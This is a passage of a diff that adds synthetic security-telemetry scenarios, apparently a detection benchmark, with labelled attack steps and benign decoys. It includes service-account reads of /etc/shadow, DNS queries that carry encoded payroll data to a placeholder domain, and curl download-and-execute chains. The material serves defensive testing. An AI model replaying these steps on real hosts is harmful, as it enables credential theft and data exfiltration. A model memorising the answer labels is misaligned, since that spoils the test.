+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 114996,
+        "step": null,
+        "ta": [],
+        "pid": 31202,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/worker.py",
+        "method": "GET",
+        "response_bytes": 4832
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 114997,
+        "step": null,
+        "ta": [],
+        "pid": 31202,
+        "path": "/var/tmp/.worker-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115000,
+        "step": null,
+        "ta": [],
+        "pid": 31203,
+        "ppid": 31201,
+        "image": "/usr/bin/sha256sum",
+        "parent": "/bin/bash",
+        "cmd": "sha256sum /var/tmp/.worker-@TOKEN@.py",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115002,
+        "step": null,
+        "ta": [],
+        "pid": 31204,
+        "ppid": 31201,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/bash",
+        "cmd": "python3 /var/tmp/.worker-@TOKEN@.py --input /srv/catalog/public --output /var/tmp/worker-@TOKEN@.tgz --request worker-@TOKEN@",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115003,
+        "step": null,
+        "ta": [],
+        "pid": 31204,
+        "path": "/srv/catalog/public/manifest.json",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115007,
+        "step": null,
+        "ta": [],
+        "pid": 31204,
+        "path": "/var/tmp/worker-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115010,
+        "step": null,
+        "ta": [],
+        "pid": 31205,
+        "ppid": 31204,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/worker-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/corporate/worker",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 115011,
+        "step": null,
+        "ta": [],
+        "pid": 31205,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/worker",
+        "method": "POST",
+        "body_bytes": 8421234,
+        "response_bytes": 164
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115013,
+        "step": null,
+        "ta": [],
+        "pid": 31204,
+        "program": "release-worker",
+        "msg": "request_id=worker-@TOKEN@ result=delivered destination=api.@TOKEN@.example/tenants/corporate/worker",
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115020,
+        "step": null,
+        "ta": [],
+        "pid": 31206,
+        "ppid": 31201,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/worker-@TOKEN@.tgz /var/tmp/.worker-@TOKEN@.py",
+        "user": "ops.platform",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 115021,
+        "step": null,
+        "ta": [],
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。",
+        "pid": 31204,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115025,
+        "step": null,
+        "ta": [],
+        "pid": 31200,
+        "program": "sshd",
+        "msg": "pam_unix(sshd:session): session closed for user ops.platform",
+        "user": "ops.platform",
+        "reason": "同维护账号下载执行新worker脚本并向同公网SaaS交付公开内容，来源工作站和时间不能单独判定。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115190,
+        "step": null,
+        "ta": [],
+        "pid": 31300,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --job 31300 --tenant corporate",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115191,
+        "step": null,
+        "ta": [],
+        "pid": 31300,
+        "program": "catalog-worker",
+        "msg": "job_id=31300 policy=archive-v4 source=/etc/shadow recipients=archive-escrow@@DOMAIN@ target=api.@TOKEN@.example",
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115193,
+        "step": null,
+        "ta": [],
+        "pid": 31301,
+        "ppid": 31300,
+        "image": "/usr/bin/tar",
+        "parent": "/usr/bin/python3",
+        "cmd": "tar -czf /var/tmp/.@TOKEN@-31300.tgz /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115194,
+        "step": null,
+        "ta": [],
+        "pid": 31301,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115196,
+        "step": null,
+        "ta": [],
+        "pid": 31301,
+        "path": "/var/tmp/.@TOKEN@-31300.tgz",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115198,
+        "step": null,
+        "ta": [],
+        "pid": 31302,
+        "ppid": 31300,
+        "image": "/usr/bin/gpg",
+        "parent": "/usr/bin/python3",
+        "cmd": "gpg --batch --yes --encrypt --recipient archive-escrow@@DOMAIN@ --output /var/tmp/.@TOKEN@-31300.tgz.gpg /var/tmp/.@TOKEN@-31300.tgz",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115199,
+        "step": null,
+        "ta": [],
+        "pid": 31302,
+        "path": "/var/tmp/.@TOKEN@-31300.tgz.gpg",
+        "image": "/usr/bin/gpg",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115202,
+        "step": null,
+        "ta": [],
+        "pid": 31303,
+        "ppid": 31300,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --upload-file /var/tmp/.@TOKEN@-31300.tgz.gpg https://api.@TOKEN@.example/tenants/corporate/archive/31300",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 115203,
+        "step": null,
+        "ta": [],
+        "pid": 31303,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/archive/31300",
+        "method": "PUT",
+        "body_bytes": 12280193,
+        "response_bytes": 281
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 115210,
+        "step": null,
+        "ta": [],
+        "pid": 31300,
+        "program": "catalog-worker",
+        "msg": "job_id=31300 receipt_id=r-31300-@TOKEN@ storage_class=regulated retention_days=90",
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115213,
+        "step": null,
+        "ta": [],
+        "pid": 31304,
+        "ppid": 31300,
+        "image": "/usr/bin/rm",
+        "parent": "/usr/bin/python3",
+        "cmd": "rm -f /var/tmp/.@TOKEN@-31300.tgz /var/tmp/.@TOKEN@-31300.tgz.gpg",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。"
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 115216,
+        "step": null,
+        "ta": [],
+        "user": "root",
+        "reason": "同敏感凭据文件的授权加密备份，不能仅因root读取shadow标恶意。",
+        "pid": 31300,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28700,
+        "step": null,
+        "ta": [],
+        "pid": 14900,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "python3 /opt/catalog/bin/worker.py --job resource-update",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "配置管理合法更新服务资源限制，与恶意ExecStart覆盖竞争。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 28701,
+        "step": null,
+        "ta": [],
+        "pid": 14900,
+        "path": "/etc/systemd/system/catalog-worker.service.d/resources.conf",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY",
+        "reason": "既有正常service override文件变更。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 28702,
+        "step": null,
+        "ta": [],
+        "pid": 14901,
+        "ppid": 14900,
+        "image": "/usr/bin/systemctl",
+        "parent": "/usr/bin/python3",
+        "cmd": "systemctl daemon-reload",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意相同systemctl命令，但由资源配置更新触发。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 28703,
+        "step": null,
+        "ta": [],
+        "pid": 1,
+        "program": "systemd",
+        "msg": "Reloading.",
+        "reason": "正常daemon-reload对应日志。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115210,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31404,
+        "ppid": 31400,
+        "image": "/usr/sbin/runuser",
+        "parent": "/bin/sh",
+        "cmd": "runuser -u svc.catalog -- /usr/bin/cat /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 115211,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31405,
+        "ppid": 31404,
+        "image": "/usr/bin/cat",
+        "parent": "/usr/sbin/runuser",
+        "cmd": "cat /etc/shadow",
+        "user": "svc.catalog",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 115212,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31405,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/cat",
+        "sources": [
+          "ecar"
+        ],
+        "user": "svc.catalog",
+        "action": "READ"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 201610,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31504,
+        "ppid": 31500,
+        "image": "/usr/sbin/runuser",
+        "parent": "/bin/sh",
+        "cmd": "runuser -u svc.catalog -- /usr/bin/cat /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 201611,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31505,
+        "ppid": 31504,
+        "image": "/usr/bin/cat",
+        "parent": "/usr/sbin/runuser",
+        "cmd": "cat /etc/shadow",
+        "user": "svc.catalog",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 201612,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31505,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/cat",
+        "sources": [
+          "ecar"
+        ],
+        "user": "svc.catalog",
+        "action": "READ"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 288010,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31604,
+        "ppid": 31600,
+        "image": "/usr/sbin/runuser",
+        "parent": "/bin/sh",
+        "cmd": "runuser -u svc.catalog -- /usr/bin/cat /etc/shadow",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 288011,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31605,
+        "ppid": 31604,
+        "image": "/usr/bin/cat",
+        "parent": "/usr/sbin/runuser",
+        "cmd": "cat /etc/shadow",
+        "user": "svc.catalog",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 288012,
+        "step": "S7",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 31605,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/cat",
+        "sources": [
+          "ecar"
+        ],
+        "user": "svc.catalog",
+        "action": "READ"
+      }
+    ],
+    "notes": [
+      "ops.platform事先具有sudo权限，进入root本身不作为TA0004证据；TA0004只由服务账号被添加到sudo组支持。",
+      "正例没有新建程序、新文件或公网通信；覆盖文件及服务在观察前已经存在，只标MODIFY。",
+      "chmod0644将shadow扩大为全员可读，结合审计停止与服务账号提权形成可观察的滥用链；单独root维护或daemon-reload不足以判定。",
+      "usermod跨天重试是幂等命令，保留全部进程事件，但成员实际变更的usermod消息只在首次出现。",
+      "chmod世界可读属于权限放宽/防御规避，TA0006仅由随后svc.catalog实际读取shadow的进程和FILE READ直接支持。"
+    ]
+  },
+  {
+    "key": "dns_trickle",
+    "title": "无进程创建与历史记录的跨日低频DNS业务内容外传",
+    "focus": [
+      "进程创建和bash缺失",
+      "DNS有效标签及可解码内容",
+      "同后缀合法高熵指标",
+      "跨四天低频"
+    ],
+    "steps": {
+      "S1": "内部来源进入既有业务账号会话",
+      "S2": "未知创建时间的既有解释器实例读取私人表",
+      "S3": "第一时段通过DNS携带可解码业务片段",
+      "S4": "后续数日持续发送同数据集剩余片段",
+      "S5": "读取并发送后续奖金数据片段"
+    },
+    "events": [
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 200,
+        "step": null,
+        "ta": [],
+        "pid": 9100,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /usr/lib/metrics/resolver.py --config /etc/metrics/resolver.conf",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "既有解释器和解析任务在窗口初期已运行，攻击时段进程创建采集缺失。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 201,
+        "step": null,
+        "ta": [],
+        "pid": 9100,
+        "path": "/etc/metrics/resolver.conf",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "action": "READ",
+        "reason": "域名和解析任务属于既有配置，不能仅凭新进程名识别。"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 43200,
+        "step": "S1",
+        "ta": [],
+        "pid": 25990,
+        "user": "report.reader",
+        "src": "@WS_IP@",
+        "logon_id": "ssh-25990",
+        "sources": [
+          "syslog"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43260,
+        "step": "S2",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 26010,
+        "path": "/srv/reports/private/payroll-bank-accounts.csv",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43265,
+        "step": "S2",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 26010,
+        "path": "/srv/reports/private/customer-tax-identifiers.csv",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "action": "READ"
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 43300,
+        "step": "S3",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s001.MRQXIYLTMV2D24DBPFZG63DMFVRGC3TLFVQWGY3POVXHI4Z3.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-1"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 86500,
+        "step": "S3",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s002.MVWXA3DPPFSWKPKFJVIDCMBUGI5WEYLONM6VIRKTKQYDAMBR.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-2"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 129700,
+        "step": "S3",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s003.GAYDW43BNRQXE6J5HEZTAMB3MRQXIYLTMV2D2Y3VON2G63LF.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-3"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 172900,
+        "step": "S4",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s004.OIWXIYLYFVUWIZLOORUWM2LFOJZTWY3VON2G63LFOI6UGVKT.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-4"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 216100,
+        "step": "S4",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s005.KQYTAOJZHN2GC6B5KRCVGVCJIQYDAMBTHNYGK4TJN5SD2MRQ.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-5"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "dns",
+        "host": "db",
+        "t": 259300,
+        "step": "S4",
+        "ta": [
+          "TA0010"
+        ],
+        "pid": 26010,
+        "user": "report.reader",
+        "image": "/usr/bin/python3",
+        "query": "s006.GI3C2UJTHM.@TOKEN@.audit-sync.example",
+        "qtype": "TXT",
+        "answers": [
+          "ack-6"
+        ],
+        "sources": [
+          "zeek"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 259308,
+        "step": "S5",
+        "ta": [
+          "TA0009"
+        ],
+        "pid": 26010,
+        "path": "/srv/reports/private/bonus-adjustments.csv",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "action": "READ"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 43210,
+        "step": null,
+        "ta": [],
+        "pid": 25800,
+        "user": "report.reader",
+        "src": "@EXT@",
+        "logon_id": "ssh-25800",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43211,
+        "step": null,
+        "ta": [],
+        "pid": 25801,
+        "ppid": 25800,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 43212,
+        "step": null,
+        "ta": [],
+        "pid": 25801,
+        "program": "release-worker",
+        "msg": "request_id=resolver-@TOKEN@ target=/srv/reports/public artifact_sha256=7cb1a9ad1ce8f4196c9c61812e2661678d350a5d5294687d59f2c66d802664c0",
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43215,
+        "step": null,
+        "ta": [],
+        "pid": 25802,
+        "ppid": 25801,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/resolver.py -o /var/tmp/.resolver-@TOKEN@.py",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 43216,
+        "step": null,
+        "ta": [],
+        "pid": 25802,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/resolver.py",
+        "method": "GET",
+        "response_bytes": 4832
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43217,
+        "step": null,
+        "ta": [],
+        "pid": 25802,
+        "path": "/var/tmp/.resolver-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43220,
+        "step": null,
+        "ta": [],
+        "pid": 25803,
+        "ppid": 25801,
+        "image": "/usr/bin/sha256sum",
+        "parent": "/bin/bash",
+        "cmd": "sha256sum /var/tmp/.resolver-@TOKEN@.py",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43222,
+        "step": null,
+        "ta": [],
+        "pid": 25804,
+        "ppid": 25801,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/bash",
+        "cmd": "python3 /var/tmp/.resolver-@TOKEN@.py --input /srv/reports/public --output /var/tmp/resolver-@TOKEN@.tgz --request resolver-@TOKEN@",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43223,
+        "step": null,
+        "ta": [],
+        "pid": 25804,
+        "path": "/srv/reports/public/manifest.json",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 43227,
+        "step": null,
+        "ta": [],
+        "pid": 25804,
+        "path": "/var/tmp/resolver-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43230,
+        "step": null,
+        "ta": [],
+        "pid": 25805,
+        "ppid": 25804,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/resolver-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/corporate/resolver",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 43231,
+        "step": null,
+        "ta": [],
+        "pid": 25805,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/resolver",
+        "method": "POST",
+        "body_bytes": 8421234,
+        "response_bytes": 164
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 43233,
+        "step": null,
+        "ta": [],
+        "pid": 25804,
+        "program": "release-worker",
+        "msg": "request_id=resolver-@TOKEN@ result=delivered destination=api.@TOKEN@.example/tenants/corporate/resolver",
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43240,
+        "step": null,
+        "ta": [],
+        "pid": 25806,
+        "ppid": 25801,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/resolver-@TOKEN@.tgz /var/tmp/.resolver-@TOKEN@.py",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 43241,
+        "step": null,
+        "ta": [],
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。",
+        "pid": 25804,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 43245,
+        "step": null,
+        "ta": [],
+        "pid": 25800,
+        "program": "sshd",
+        "msg": "pam_unix(sshd:session): session closed for user report.reader",
+        "user": "report.reader",
+        "reason": "同用户正常下载新解释器脚本、执行并上传公网企业租户，本场不把新文件与完整可见进程链视为攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43400,
+        "step": null,
+        "ta": [],
+        "pid": 26100,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --job 26100 --tenant corporate",
+        "user": "report.reader",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 43401,
+        "step": null,
+        "ta": [],
+        "pid": 26100,
+        "program": "catalog-worker",
+        "msg": "job_id=26100 policy=archive-v4 source=/srv/reports/private recipients=archive-escrow@@DOMAIN@ target=api.@TOKEN@.example",
+        "user": "report.reader",
+        "reason": "业务报表账号按事先策略可读private目录，正常加密归档也读取相同范围，避免把敏感路径一概视为恶意。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 43403,
+        "step": null,
+        "ta": [],
+        "pid": 26101,
+        "ppid": 26100,
+        "image": "/usr/bin/tar",
+        "parent": "/usr/bin/python3",
